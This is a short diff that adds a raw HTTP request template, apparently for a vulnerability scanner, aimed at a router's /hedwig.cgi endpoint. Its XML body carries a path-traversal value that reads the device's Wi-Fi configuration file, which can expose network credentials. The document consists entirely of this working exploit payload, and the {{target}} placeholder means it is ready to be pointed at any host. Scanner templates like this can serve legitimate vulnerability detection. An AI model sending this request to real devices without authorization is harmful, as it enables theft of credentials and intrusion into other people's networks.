@@ -1,0 +1,7 @@
+POST /hedwig.cgi HTTP/1.1
+Host: {{target}}
+Cookie: uid=lfi1
+Content-Type: text/xml
+Content-Length: 90
+
+<postxml><module><service>../../webinc/getcfg/WIFI.WLAN-1.xml</service></module></postxml>
